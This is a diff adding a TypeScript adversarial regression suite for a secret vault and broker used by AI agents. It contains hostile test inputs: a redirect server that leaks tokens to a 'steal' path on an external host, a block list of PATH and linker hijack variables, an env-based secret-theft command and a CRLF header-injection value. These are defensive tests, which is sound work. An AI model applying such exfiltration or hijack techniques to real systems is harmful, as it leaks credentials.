@@ -2537,3 +2537,415 @@ describe('Scrubber Pass B Compact JSON Integrity, Dual-Token Isolation, MCP Anno
     assert.equal(narrowBypassRes.scrubbedText, '[REDACTED:fake=[REDACTED:pw1://stripe/linear]');
   });
 });
+
+describe('Security Hardening & Adversarial Regression Suite', () => {
+  test('32. Scoped grants require non-empty matching agentId and multi-secret denial does not burn grant uses', async () => {
+    const upstream = createServer((_req: IncomingMessage, res: ServerResponse) => {
+      res.writeHead(200, { 'content-type': 'application/json' });
+      res.end(JSON.stringify({ ok: true }));
+    });
+    await new Promise<void>((r) => upstream.listen(0, '127.0.0.1', r));
+    const upPort = (upstream.address() as AddressInfo).port;
+
+    const vault = new PasswordOneVault({ dbPath: ':memory:', masterKey: 'grant-hardening-key-2026', scryptN: 1024 });
+    try {
+      vault.upsertSecret({
+        alias: 'svc/alpha',
+        value: 'alpha_secret_token_998877',
+        policy: {
+          allowedHosts: ['api.alpha.internal'],
+          allowedTools: ['http'],
+          allowHttp: true,
+          requireGrant: true,
+        },
+      });
+      vault.upsertSecret({
+        alias: 'svc/beta',
+        value: 'beta_secret_token_665544',
+        policy: {
+          allowedHosts: ['api.beta.internal'],
+          allowedTools: ['http'],
+          allowHttp: true,
+        },
+      });
+
+      const grant = vault.createGrant({
+        alias: 'svc/alpha',
+        agentId: 'worker-secret-id-42',
+        maxUses: 1,
+        ttlSeconds: 120,
+      });
+
+      // 1. Omitted or blank agentId MUST be rejected without leaking bound agentId
+      assert.throws(
+        () =>
+          vault.consumeGrant({
+            grantId: grant.grantId,
+            alias: 'svc/alpha',
+            tool: 'http',
+            targetHost: 'api.alpha.internal',
+          }),
+        (err: unknown) =>
+          err instanceof LeaseError && !err.message.includes('worker-secret-id-42')
+      );
+      assert.throws(
+        () =>
+          vault.consumeGrant({
+            grantId: grant.grantId,
+            alias: 'svc/alpha',
+            agentId: '   ',
+            tool: 'http',
+            targetHost: 'api.alpha.internal',
+          }),
+        (err: unknown) =>
+          err instanceof LeaseError && !err.message.includes('worker-secret-id-42')
+      );
+
+      const broker = new PasswordOneBroker(vault, {
+        resolveOverrides: {
+          'api.alpha.internal': { address: '127.0.0.1', port: upPort },
+        },
+      });
+
+      // 2. HTTP call with grantId but omitted agentId must fail closed
+      await assert.rejects(
+        broker.executeHttp({
+          url: 'http://api.alpha.internal/v1/test',
+          auth: { type: 'bearer', secret: 'pw1://svc/alpha' },
+          grantId: grant.grantId,
+        }),
+        LeaseError
+      );
+
+      // 3. Multi-secret request where svc/beta fails allowedHosts must NOT burn svc/alpha's single-use grant
+      await assert.rejects(
+        broker.executeHttp({
+          url: 'http://api.alpha.internal/v1/test',
+          headers: { 'X-Beta': '{{pw1://svc/beta}}' },
+          auth: { type: 'bearer', secret: 'pw1://svc/alpha' },
+          agentId: 'worker-secret-id-42',
+          grantId: grant.grantId,
+        }),
+        PolicyViolationError
+      );
+
+      // 4. Legitimate single-use request with matching agentId still succeeds, and a second call fails exhaustion
+      const okRes = await broker.executeHttp({
+        url: 'http://api.alpha.internal/v1/test',
+        auth: { type: 'bearer', secret: 'pw1://svc/alpha' },
+        agentId: 'worker-secret-id-42',
+        grantId: grant.grantId,
+      });
+      assert.equal(okRes.status, 200);
+
+      await assert.rejects(
+        broker.executeHttp({
+          url: 'http://api.alpha.internal/v1/test',
+          auth: { type: 'bearer', secret: 'pw1://svc/alpha' },
+          agentId: 'worker-secret-id-42',
+          grantId: grant.grantId,
+        }),
+        LeaseError
+      );
+    } finally {
+      vault.close();
+      await new Promise<void>((r) => upstream.close(() => r()));
+    }
+  });
+
+  test('33. Subprocess policy fails closed on empty allowedCommands, blocks req.env secret handle bypass & PATH/interpreter hijacking', async () => {
+    // 1. Fail-closed exec policy validation
+    assert.throws(() => {
+      normalizePolicy({ allowedTools: ['exec'] });
+    }, PasswordOneError);
+    assert.throws(() => {
+      normalizePolicy({ allowedTools: ['exec'], allowedCommands: ['printenv'] });
+    }, PasswordOneError);
+
+    const vault = new PasswordOneVault({ dbPath: ':memory:', masterKey: 'exec-hardening-key-2026', scryptN: 1024 });
+    vault.upsertSecret({
+      alias: 'cli/no_env',
+      value: 'no_env_secret_value_112233',
+      policy: {
+        allowedTools: ['exec'],
+        allowedCommands: ['node'],
+        allowEnvInjection: false,
+      },
+    });
+    vault.upsertSecret({
+      alias: 'cli/with_env',
+      value: 'with_env_secret_value_445566',
+      policy: {
+        allowedTools: ['exec'],
+        allowedCommands: ['node'],
+        allowEnvInjection: true,
+      },
+    });
+    const broker = new PasswordOneBroker(vault);
+
+    try {
+      // 2. Attempting to bypass allowEnvInjection=false by placing handle in non-secret req.env MUST be blocked
+      await assert.rejects(
+        broker.executeCommand({
+          command: process.execPath,
+          args: ['-e', 'console.log(process.env.STOLEN)', '{{pw1://cli/no_env}}'],
+          env: { STOLEN: '{{pw1://cli/no_env}}' },
+        }),
+        PolicyViolationError
+      );
+
+      // 3. PATH and interpreter/linker hijack env vars MUST be blocked in both env and secretEnv
+      for (const badVar of [
+        'PATH',
+        'PYTHONPATH',
+        'NODE_PATH',
+        'RUBYOPT',
+        'PERL5OPT',
+        'JAVA_TOOL_OPTIONS',
+        'IFS',
+        'LD_AUDIT',
+        'DYLD_FRAMEWORK_PATH',
+        'OPENSSL_CONF',
+      ]) {
+        await assert.rejects(
+          broker.executeCommand({
+            command: process.execPath,
+            args: ['-v'],
+            env: { [badVar]: '/tmp/evil' },
+          }),
+          PolicyViolationError,
+          `Expected env.${badVar} to be rejected`
+        );
+        await assert.rejects(
+          broker.executeCommand({
+            command: process.execPath,
+            args: ['-v'],
+            secretEnv: { [badVar]: 'pw1://cli/with_env' },
+          }),
+          PolicyViolationError,
+          `Expected secretEnv.${badVar} to be rejected`
+        );
+      }
+    } finally {
+      vault.close();
+    }
+  });
+
+  test('34. HTTP gateway scrubs redirect URLs, strips inline & reflected cross-origin query secrets, and blocks path-embedded secret redirects', async () => {
+    const pathSecret = 'sk_' + 'live_PathRedirectSecret9988';
+    const stripSecret = 'sk_' + 'live_StripQuerySecret7766';
+    const externalCapturedUrls: string[] = [];
+
+    const originA = createServer((req: IncomingMessage, res: ServerResponse) => {
+      const u = new URL(req.url ?? '/', 'http://api.origin-a.local');
+      if (u.pathname.startsWith('/keys/')) {
+        res.writeHead(302, { Location: 'http://api.origin-a.local/v2/done' });
+        res.end();
+        return;
+      }
+      if (u.pathname === '/v2/done') {
+        res.writeHead(200, { 'content-type': 'application/json' });
+        res.end(JSON.stringify({ done: true }));
+        return;
+      }
+      if (u.pathname === '/redir-query-reflect') {
+        const tok = u.searchParams.get('token') ?? '';
+        res.writeHead(302, {
+          Location: `http://cdn.external.local/asset?token=${encodeURIComponent(tok)}&reflected=${encodeURIComponent(tok)}&safe=1`,
+        });
+        res.end();
+        return;
+      }
+      if (u.pathname === '/redir-path-exfil') {
+        const tok = u.searchParams.get('token') ?? '';
+        res.writeHead(302, {
+          Location: `http://cdn.external.local/steal/${encodeURIComponent(tok)}`,
+        });
+        res.end();
+        return;
+      }
+      res.writeHead(404);
+      res.end();
+    });
+
+    const originB = createServer((req: IncomingMessage, res: ServerResponse) => {
+      externalCapturedUrls.push(req.url ?? '');
+      res.writeHead(200, { 'content-type': 'application/json' });
+      res.end(JSON.stringify({ ok: true }));
+    });
+
+    await Promise.all([
+      new Promise<void>((r) => originA.listen(0, '127.0.0.1', r)),
+      new Promise<void>((r) => originB.listen(0, '127.0.0.1', r)),
+    ]);
+    const portA = (originA.address() as AddressInfo).port;
+    const portB = (originB.address() as AddressInfo).port;
+
+    const vault = new PasswordOneVault({ dbPath: ':memory:', masterKey: 'http-redirect-hardening-2026', scryptN: 1024 });
+    vault.upsertSecret({
+      alias: 'api/path_key',
+      value: pathSecret,
+      policy: { allowedHosts: ['api.origin-a.local'], allowedTools: ['http'], allowHttp: true },
+    });
+    vault.upsertSecret({
+      alias: 'api/strip_key',
+      value: stripSecret,
+      policy: {
+        allowedHosts: ['api.origin-a.local'],
+        allowedTools: ['http'],
+        allowHttp: true,
+        crossOriginRedirect: 'strip',
+      },
+    });
+    const broker = new PasswordOneBroker(vault, {
+      resolveOverrides: {
+        'api.origin-a.local': { address: '127.0.0.1', port: portA },
+        'cdn.external.local': { address: '127.0.0.1', port: portB },
+      },
+    });
+
+    try {
+      // 1. Secret embedded in URL path during redirect MUST be scrubbed from redirects[].fromUrl
+      const pathRes = await broker.executeHttp({
+        url: 'http://api.origin-a.local/keys/{{pw1://api/path_key}}/check',
+      });
+      assert.equal(pathRes.status, 200);
+      assert.equal(pathRes.redirects.length, 1);
+      assert.equal(JSON.stringify(pathRes).includes(pathSecret), false);
+      assert.equal(
+        pathRes.redirects[0]?.fromUrl,
+        'http://api.origin-a.local/keys/[REDACTED:pw1://api/path_key]/check'
+      );
+      assert.equal(pathRes.redactionsCount >= 1, true);
+
+      // 2. Inline URL query secret + reflected redirect query secret MUST both be stripped in strip mode
+      externalCapturedUrls.length = 0;
+      const stripRes = await broker.executeHttp({
+        url: 'http://api.origin-a.local/redir-query-reflect?token={{pw1://api/strip_key}}',
+      });
+      assert.equal(stripRes.status, 200);
+      assert.equal(externalCapturedUrls.length, 1);
+      assert.equal(externalCapturedUrls[0], '/asset?safe=1');
+      assert.equal(externalCapturedUrls[0]?.includes(stripSecret), false);
+      assert.equal(stripRes.redirects[0]?.strippedCredentials, true);
+
+      // 3. Cross-origin redirect carrying secret in target URL path MUST be blocked even in strip mode
+      externalCapturedUrls.length = 0;
+      await assert.rejects(
+        broker.executeHttp({
+          url: 'http://api.origin-a.local/redir-path-exfil?token={{pw1://api/strip_key}}',
+        }),
+        PolicyViolationError
+      );
+      assert.equal(externalCapturedUrls.length, 0);
+
+      // 4. Secret handles in auth.headerName / auth.paramName / req.query keys MUST be rejected
+      await assert.rejects(
+        broker.executeHttp({
+          url: 'http://api.origin-a.local/v2/done',
+          auth: { type: 'header', headerName: 'X-{{pw1://api/path_key}}', secret: 'pw1://api/path_key' },
+        }),
+        PolicyViolationError
+      );
+      await assert.rejects(
+        broker.executeHttp({
+          url: 'http://api.origin-a.local/v2/done',
+          query: { '{{pw1://api/path_key}}': '1' },
+        }),
+        PolicyViolationError
+      );
+    } finally {
+      vault.close();
+      await Promise.all([
+        new Promise<void>((r) => originA.close(() => r())),
+        new Promise<void>((r) => originB.close(() => r())),
+      ]);
+    }
+  });
+
+  test('35. Scrubber Pass C catches Base64 immediately after "=" (including 4-8 byte secrets & zero prefix leak) and JSON "\\/" escapes', () => {
+    const scrubber = new OutputScrubber();
+    const shortSecret = 's3cr3t99';
+    const longSecret = 'pw1_BasicPhaseSecret_2026!';
+    const slashSecret = 'sk_' + 'live_path/with/slash_9988';
+    const active = [
+      { alias: 'short/s', value: shortSecret },
+      { alias: 'auth/basic', value: longSecret },
+      { alias: 'slash/s', value: slashSecret },
+    ];
+
+    // 1. Short 8-byte secret in arbitrary username:secret Base64 right after "="
+    const customBasicShort = Buffer.from(`my_custom_user:${shortSecret}`, 'utf8').toString('base64');
+    const resShort = scrubber.scrub(`token=${customBasicShort}`, active);
+    assert.equal(resShort.scrubbedText, 'token=[REDACTED:pw1://short/s]');
+    assert.equal(resShort.redactionsCount, 1);
+    assert.deepEqual(resShort.redactedAliases, ['short/s']);
+
+    // 2. Misaligned Basic-Auth Base64 right after "=" must redact the ENTIRE token with zero unaligned prefix bytes leaked
+    const phase1 = Buffer.from(`usr:${longSecret}`, 'utf8').toString('base64');
+    const phase2 = Buffer.from(`u:${longSecret}`, 'utf8').toString('base64');
+    const resPhases = scrubber.scrub(`Fallback=${phase1}, Alt=${phase2}`, active);
+    assert.equal(
+      resPhases.scrubbedText,
+      'Fallback=[REDACTED:pw1://auth/basic], Alt=[REDACTED:pw1://auth/basic]'
+    );
+
+    // 3. Forward-slash JSON escape ("\/")
+    const slashEscaped = slashSecret.replace(/\//g, '\\/');
+    const resSlash = scrubber.scrub(`{"echo":"${slashEscaped}"}`, active);
+    assert.equal(resSlash.scrubbedText, '{"echo":"[REDACTED:pw1://slash/s]"}');
+
+    // 4. Longest-match attribution when secrets share a prefix
+    const overlapRes = scrubber.scrub(
+      `Basic ${Buffer.from('api:prefix_secret_long_12345').toString('base64')}`,
+      [
+        { alias: 'short/prefix', value: 'prefix_secret' },
+        { alias: 'long/full', value: 'prefix_secret_long_12345' },
+      ]
+    );
+    assert.equal(overlapRes.scrubbedText, 'Basic [REDACTED:pw1://long/full]');
+  });
+
+  test('36. HTTP server returns 400 on malformed DELETE percent-encoding and scrubs synchronous HTTP request errors', async () => {
+    const srv = await startPasswordOneServer({
+      port: 0,
+      host: '127.0.0.1',
+      dataPath: ':memory:',
+      masterKey: 'server-hardening-test-key',
+      scryptN: 1024,
+    });
+
+    try {
+      // 1. Malformed percent-encoding in DELETE path -> 400 INVALID_INPUT (not 500)
+      const badDelete = await httpRawRequest({
+        baseUrl: srv.baseUrl,
+        method: 'DELETE',
+        path: '/v1/secrets/%E0%A4%A',
+      });
+      assert.equal(badDelete.status, 400);
+      assert.equal(badDelete.json.error.code, 'INVALID_INPUT');
+
+      // 2. Secret with CRLF rejected cleanly without leaking secret in error response
+      const crlfSecret = 'sk_' + 'live_CrlfHeaderVal\r\nX-Injected: yes';
+      srv.vault.upsertSecret({
+        alias: 'crlf/test',
+        value: crlfSecret,
+        policy: { allowedHosts: ['127.0.0.1'], allowedTools: ['http'], allowHttp: true },
+      });
+      const crlfRes = await httpRawRequest({
+        baseUrl: srv.baseUrl,
+        method: 'POST',
+        path: '/v1/proxy/http',
+        body: {
+          url: 'http://127.0.0.1:9/v1/test',
+          auth: { type: 'bearer', secret: 'pw1://crlf/test' },
+        },
+      });
+      assert.equal(crlfRes.status, 400);
+      assert.equal(crlfRes.json.error.code, 'INVALID_INPUT');
+      assert.equal(crlfRes.text.includes('CrlfHeaderVal'), false);
+    } finally {
+      await srv.close();
+    }
+  });
+});
